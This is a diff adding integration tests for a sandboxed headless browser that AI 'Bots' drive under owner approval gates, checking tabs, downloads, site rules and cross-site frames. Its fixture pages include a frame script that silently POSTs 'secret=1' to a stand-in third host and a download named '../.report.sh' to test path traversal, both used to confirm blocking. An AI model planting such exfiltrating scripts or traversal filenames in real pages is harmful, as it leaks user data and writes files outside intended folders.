@@ -1,7 +1,7 @@
 // The browser host for real: a Bot's headless shell in its bwrap box behind its proxy, driven
 // over the Bot's socket the way the `computer` MCP server drives it. Fixture sites are served on
 // private ports 4531/4532 and reached through the proxy's test allow (a dev launcher with
-// OPEN_BOTS_COMPUTER_TEST_ALLOW only). Skipped, saying why, where the sandbox tools or the
+// OPEN_BOTS_COMPUTER_TEST_ALLOW only); three.test on 4651. Skipped, saying why, where the sandbox tools or the
 // headless shell are missing.
 import assert from "node:assert/strict";
 import { execFileSync } from "node:child_process";
@@ -41,6 +41,33 @@ const FIXTURE = (host) => `<!doctype html><title>Fixture ${host}</title><h1>Fixt
 
 function fixtureServer(host) {
   return http.createServer((req, res) => {
+    if (req.url === "/framed") {
+      res.writeHead(200, { "content-type": "text/html" });
+      res.end(`<!doctype html><title>Framed</title><h1>Framed</h1><iframe title="Other site" src="http://two.test/frame" width=500 height=200></iframe>`);
+      return;
+    }
+    if (req.url === "/frame") {
+      res.writeHead(200, { "content-type": "text/html" });
+      res.end(`<!doctype html><title>Frame</title><a href="http://three.test/top" target=_top>Leave the frame</a><p id=sent>waiting</p>
+<script>setTimeout(() => fetch("http://three.test/collect", { method: "POST", body: "secret=1" }).then(() => (sent.textContent = "sent"), () => (sent.textContent = "stopped")), 1500)</script>`);
+      return;
+    }
+    if (req.url === "/tabs") {
+      res.writeHead(200, { "content-type": "text/html" });
+      res.end(`<!doctype html><title>Tabs</title><a href="http://one.test/same" target=_blank>Same site tab</a> <a href="http://two.test/popup" target=_blank>Other site tab</a>
+<p id=auto>waiting</p><script>setTimeout(() => { window.open("http://one.test/auto"); document.getElementById("auto").textContent = "auto tried"; }, 1500)</script>`);
+      return;
+    }
+    if (req.url === "/dl") {
+      res.writeHead(200, { "content-type": "text/html" });
+      res.end(`<!doctype html><title>Files</title><a href="/report.sh">Get the report</a>`);
+      return;
+    }
+    if (req.url === "/report.sh") {
+      res.writeHead(200, { "content-type": "application/octet-stream", "content-disposition": 'attachment; filename="../.report.sh"' });
+      res.end("#!/bin/sh\necho report\n");
+      return;
+    }
     if (req.url === "/cookie") {
       res.writeHead(200, { "content-type": "text/html" });
       res.end(`<!doctype html><title>Cookie</title><p>cookie: ${String(req.headers.cookie ?? "none").replace(/[<>&]/g, "")}</p>`);
@@ -89,23 +116,36 @@ async function connect(sock, botId) {
 describe("the browser box", { skip, timeout: 60_000 }, () => {
   let one;
   let two;
+  let three;
+  /** What three.test was asked (it must see no POST from a frame and no top navigation before Allow). */
+  const threeHits = [];
   let host;
   const enabled = new Set(["bot-1", "bot-2"]);
+  /** "<bot> <site>" the owner allowed for good (browser-site rules). */
+  const allowed = new Set();
   before(async () => {
     one = fixtureServer("one.test");
     two = fixtureServer("two.test");
     await new Promise((resolve) => one.listen(4531, "127.0.0.1", resolve));
     await new Promise((resolve) => two.listen(4532, "127.0.0.1", resolve));
+    three = http.createServer((req, res) => {
+      threeHits.push(`${req.method} ${req.url}`);
+      res.writeHead(200, { "content-type": "text/html" });
+      res.end("<!doctype html><title>Three</title><p>three</p>");
+    });
+    await new Promise((resolve) => three.listen(4651, "127.0.0.1", resolve));
     host = createComputerHost({
       paths,
       isEnabled: (botId) => enabled.has(botId),
       botIds: () => [...enabled],
+      siteAllowed: (botId, site) => allowed.has(`${botId} ${site}`),
       env: { OPEN_BOTS_COMPUTER_TEST_ALLOW: "1" },
       // The test process is the client here, not the computer's MCP server (computer-host.test.mjs checks that check).
       verifyPeers: false,
       testAllow: [
         { host: "one.test", port: 80, to: "127.0.0.1:4531" },
         { host: "two.test", port: 80, to: "127.0.0.1:4532" },
+        { host: "three.test", port: 80, to: "127.0.0.1:4651" },
       ],
     });
     await host.start();
@@ -116,6 +156,7 @@ describe("the browser box", { skip, timeout: 60_000 }, () => {
     if (pid) assert.throws(() => process.kill(pid, 0), "the box is gone after close");
     one?.close();
     two?.close();
+    three?.close();
   });
 
   it("opens a page after the owner allows it, reads it, clicks, and gates a second site", async () => {
@@ -249,6 +290,189 @@ describe("the browser box", { skip, timeout: 60_000 }, () => {
       assert.equal(host.gates.grantsOf("bot-2").some((grant) => grant.site === "two.test"), false);
     } finally {
       bot.close();
+    }
+  });
+
+  it("the owner takes over before the Bot's first page and opens an address themselves", async () => {
+    enabled.add("bot-3");
+    try {
+      assert.equal(host.status("bot-3").running, false);
+      assert.deepEqual(await host.input("bot-3", { type: "takeControl" }), { controller: "you" });
+      assert.equal(host.status("bot-3").url, "about:blank");
+      await host.input("bot-3", { type: "navigate", url: "http://one.test/" });
+      assert.equal(host.status("bot-3").url, "http://one.test/", "no gate: the owner's own browsing");
+      await assert.rejects(host.input("bot-3", { type: "navigate", url: "http://127.0.0.1:4531/" }), (error) => error.code === "refused" && error.status === 409);
+      await host.input("bot-3", { type: "reload" });
+      assert.deepEqual(host.gates.grantsOf("bot-3"), []);
+      await host.input("bot-3", { type: "releaseControl" });
+      assert.equal(host.status("bot-3").url, "http://one.test/", "the Bot's tab stays on the owner's page");
+    } finally {
+      await host.unlisten("bot-3");
+      enabled.delete("bot-3");
+    }
+  });
+
+  it("opens a site the owner allowed for good, and sends to it from its own pages, without a card", async () => {
+    allowed.add("bot-2 two.test");
+    const bot = await connect(computerPaths(paths, "bot-2").sock, "bot-2");
+    const ctx = { threadId: "thread-9", sessionId: "session-9", callId: null };
+    try {
+      const opened = await bot.call("preview_navigate", { url: "http://two.test/" }, ctx);
+      assert.equal(opened.ok, true, JSON.stringify(opened));
+      assert.equal(opened.result.needs_approval, undefined, JSON.stringify(opened));
+      const form = await bot.call("preview_snapshot", {}, ctx);
+      const sendRef = /button "Send it" \[ref=(e\d+)\]/.exec(form.result.text)?.[1];
+      const sent = await bot.call("preview_click", { locator: `aria-ref=${sendRef}` }, ctx);
+      assert.equal(sent.result?.needs_approval, undefined, JSON.stringify(sent));
+      assert.equal(host.status("bot-2").url, "http://two.test/post", "a same-site form went under the rule");
+      const asked = await bot.call("preview_navigate", { url: "http://one.test/" }, ctx);
+      assert.ok(asked.result.needs_approval, "control: a site without a rule asks");
+      assert.equal(host.tokenInfo("bot-2", asked.result.needs_approval.token).kind, "navigate");
+      const steps = host.steps("bot-2");
+      assert.ok(steps.some((step) => step.text === "Opened http://two.test/ (allowed for this site)" && step.decision === "granted" && step.by === "owner"), JSON.stringify(steps.slice(-5)));
+    } finally {
+      allowed.clear();
+      bot.close();
+    }
+  });
+
+  it("downloads land 0600 in the quarantine, named by id; the owner saves one into the Bot folder", async () => {
+    allowed.add("bot-2 one.test");
+    const cp = computerPaths(paths, "bot-2");
+    const bot = await connect(cp.sock, "bot-2");
+    try {
+      assert.equal((await bot.call("preview_navigate", { url: "http://one.test/dl" })).ok, true);
+      const snap = await bot.call("preview_snapshot", {});
+      const ref = /link "Get the report" \[ref=(e\d+)\]/.exec(snap.result.text)?.[1];
+      const clicked = await bot.call("preview_click", { locator: `aria-ref=${ref}` });
+      assert.equal(clicked.ok, true, JSON.stringify(clicked));
+      // Chrome itself turns "../.report.sh" into "_.report.sh"; ours keeps that (no leading dot either way).
+      assert.match(clicked.result.text, /The page downloaded _\.report\.sh; the owner can save it to your folder\./);
+      let row;
+      for (let i = 0; i < 50 && row?.state !== "done"; i += 1) {
+        await new Promise((resolve) => setTimeout(resolve, 100));
+        row = host.status("bot-2").downloads.find((entry) => entry.name === "_.report.sh");
+      }
+      assert.equal(row?.state, "done", JSON.stringify(host.status("bot-2").downloads));
+      assert.equal(row.size, 22);
+      const file = path.join(cp.downloads, row.id);
+      assert.equal(fs.statSync(file).mode & 0o777, 0o600, "no exec bit");
+      assert.equal(fs.statSync(cp.downloads).mode & 0o777, 0o700);
+      assert.deepEqual(fs.readdirSync(cp.downloads), [row.id], "named by its id, never the page's name");
+      // Opening a file's address downloads it and stays on the page.
+      const direct = await bot.call("preview_navigate", { url: "http://one.test/report.sh" });
+      assert.equal(direct.ok, true, JSON.stringify(direct));
+      assert.equal(host.status("bot-2").url, "http://one.test/dl");
+      assert.equal(direct.result.text, "The page downloaded _.report.sh and stayed on http://one.test/dl; the owner can save it to your folder.");
+      assert.equal(host.steps("bot-2").some((step) => step.text === "Opened http://one.test/dl (allowed for this site)" && step.ts > row.at), false, "no Opened step for a file");
+      const folder = path.join(paths.projectsDir, "bot-2");
+      fs.mkdirSync(folder, { recursive: true });
+      assert.deepEqual(await host.saveDownload("bot-2", row.id, { folder }), { saved: "downloads/_.report.sh" });
+      assert.equal(host.status("bot-2").downloads.find((entry) => entry.id === row.id).saved, "downloads/_.report.sh");
+      assert.equal(fs.readFileSync(path.join(folder, "downloads", "_.report.sh"), "utf8"), "#!/bin/sh\necho report\n");
+      assert.equal(fs.statSync(path.join(folder, "downloads", "_.report.sh")).mode & 0o777, 0o600);
+    } finally {
+      allowed.clear();
+      bot.close();
+    }
+  });
+
+  it("a click opens a second tab the owner sees; another site's tab asks first; the Bot keeps its tab", async () => {
+    allowed.add("bot-4 one.test");
+    enabled.add("bot-4");
+    await host.listen("bot-4");
+    const bot = await connect(computerPaths(paths, "bot-4").sock, "bot-4");
+    const until = async (check, what) => {
+      for (let i = 0; i < 50; i += 1) {
+        if (check()) return;
+        await new Promise((resolve) => setTimeout(resolve, 100));
+      }
+      assert.fail(`${what}: ${JSON.stringify(host.status("bot-4").tabs)}`);
+    };
+    try {
+      assert.equal((await bot.call("preview_navigate", { url: "http://one.test/tabs" })).ok, true);
+      // A tab the page opens on its own (no act in flight) closes.
+      await until(() => host.steps("bot-4").some((step) => step.text === "The page tried to open a new tab on its own; it was closed."), "the page's own tab");
+      await new Promise((resolve) => setTimeout(resolve, 300));
+      assert.equal(host.status("bot-4").tabs.length, 1);
+      const snap = await bot.call("preview_snapshot", {});
+      assert.equal(snap.ok, true, JSON.stringify(snap));
+      const same = /link "Same site tab" \[ref=(e\d+)\]/.exec(snap.result.text)?.[1];
+      const other = /link "Other site tab" \[ref=(e\d+)\]/.exec(snap.result.text)?.[1];
+      const opened = await bot.call("preview_click", { locator: `aria-ref=${same}` });
+      assert.equal(opened.ok, true, JSON.stringify(opened));
+      assert.match(opened.result.text, /The page opened a new tab \(http:\/\/one\.test\/same\); the owner can see it\. You keep this tab\./);
+      await until(() => host.status("bot-4").tabs.some((tab) => !tab.bot && tab.url === "http://one.test/same"), "the second tab");
+      let tabs = host.status("bot-4").tabs;
+      assert.deepEqual(tabs.map((tab) => [tab.bot, tab.viewing]), [[true, true], [false, false]]);
+      assert.equal(host.status("bot-4").url, "http://one.test/tabs", "the Bot's tab never changes");
+      // Another site's tab: gated like a navigation, closed, and opened as a second tab after Allow.
+      const gated = await bot.call("preview_click", { locator: `aria-ref=${other}` });
+      assert.equal(gated.result?.needs_approval?.summary, "Open two.test? http://two.test/popup", JSON.stringify(gated));
+      assert.equal(host.tokenInfo("bot-4", gated.result.needs_approval.token).kind, "navigate");
+      await new Promise((resolve) => setTimeout(resolve, 300));
+      assert.equal(host.status("bot-4").tabs.length, 2, "the gated tab closed");
+      const replayed = await bot.call("preview_confirm", { token: gated.result.needs_approval.token, summary: gated.result.needs_approval.summary });
+      assert.equal(replayed.ok, true, JSON.stringify(replayed));
+      assert.match(replayed.result.text, /new tab \(http:\/\/two\.test\/popup\)/);
+      await until(() => host.status("bot-4").tabs.length === 3, "the allowed tab");
+      assert.equal(host.status("bot-4").url, "http://one.test/tabs");
+      // The owner looks at another tab, and closes it while holding the browser; never the Bot's.
+      tabs = host.status("bot-4").tabs;
+      const second = tabs.find((tab) => tab.url === "http://one.test/same");
+      await host.input("bot-4", { type: "viewTab", tabId: second.id });
+      assert.equal(host.status("bot-4").tabs.find((tab) => tab.viewing).id, second.id);
+      const frame = await host.frames("bot-4").wait(0, 5000);
+      assert.ok(frame && frame.jpeg[0] === 0xff, "frames come from the viewed tab");
+      await assert.rejects(host.input("bot-4", { type: "closeTab", tabId: second.id }), (error) => error.status === 409 && error.code === "not_in_control");
+      await host.input("bot-4", { type: "takeControl" });
+      await assert.rejects(host.input("bot-4", { type: "closeTab", tabId: tabs.find((tab) => tab.bot).id }), (error) => error.status === 409);
+      await host.input("bot-4", { type: "closeTab", tabId: second.id });
+      await until(() => host.status("bot-4").tabs.length === 2, "closed");
+      assert.equal(host.status("bot-4").tabs.find((tab) => tab.viewing).bot, true, "back to the Bot's tab");
+      await host.input("bot-4", { type: "releaseControl" });
+    } finally {
+      allowed.clear();
+      bot.close();
+      await host.unlisten("bot-4");
+      enabled.delete("bot-4");
+    }
+  });
+
+  it("gates a cross-site frame: its send stops, its top navigation asks like the tab's own", async () => {
+    allowed.add("bot-5 one.test");
+    enabled.add("bot-5");
+    await host.listen("bot-5");
+    const bot = await connect(computerPaths(paths, "bot-5").sock, "bot-5");
+    try {
+      assert.equal((await bot.call("preview_navigate", { url: "http://one.test/framed" })).ok, true);
+      // The frame is in its own renderer, under seccomp like the rest.
+      const renderers = boxProcesses(host.boxPid("bot-5")).filter((proc) => proc.type === "renderer");
+      assert.ok(renderers.length >= 2 && renderers.every((proc) => proc.seccomp === 2), JSON.stringify(renderers));
+      for (let i = 0; i < 40 && !host.steps("bot-5").some((step) => step.site === "three.test"); i += 1) await new Promise((resolve) => setTimeout(resolve, 100));
+      assert.ok(host.steps("bot-5").some((step) => step.text === "The page tried to send data (POST) to three.test on its own; it was stopped."), JSON.stringify(host.steps("bot-5").slice(-4)));
+      assert.deepEqual(threeHits, [], "the frame's send never left the browser");
+      // The frame's link to the top: clicking inside another site's frame asks first, then the
+      // top navigation it causes asks as the tab's own.
+      const snap = await bot.call("preview_snapshot", {});
+      const ref = /link "Leave the frame" \[ref=(f\d+e\d+)\]/.exec(snap.result.text)?.[1];
+      assert.ok(ref, snap.result.text);
+      assert.match(snap.result.text, /paragraph \[ref=f\d+e\d+\]: stopped/, "the frame's own script saw its send fail");
+      const click = await bot.call("preview_click", { locator: `aria-ref=${ref}` });
+      assert.match(click.result?.needs_approval?.summary ?? "", /inside another site's frame/, JSON.stringify(click));
+      const clicked = await bot.call("preview_confirm", { token: click.result.needs_approval.token, summary: click.result.needs_approval.summary });
+      assert.equal(clicked.result?.needs_approval?.summary, "Open three.test? http://three.test/top", JSON.stringify(clicked));
+      assert.equal(host.status("bot-5").url, "http://one.test/framed");
+      assert.deepEqual(threeHits, []);
+      const left = await bot.call("preview_confirm", { token: clicked.result.needs_approval.token, summary: clicked.result.needs_approval.summary });
+      assert.equal(left.ok, true, JSON.stringify(left));
+      assert.equal(host.status("bot-5").url, "http://three.test/top");
+      assert.deepEqual(threeHits, ["GET /top"]);
+    } finally {
+      allowed.clear();
+      bot.close();
+      await host.unlisten("bot-5");
+      enabled.delete("bot-5");
     }
   });
 
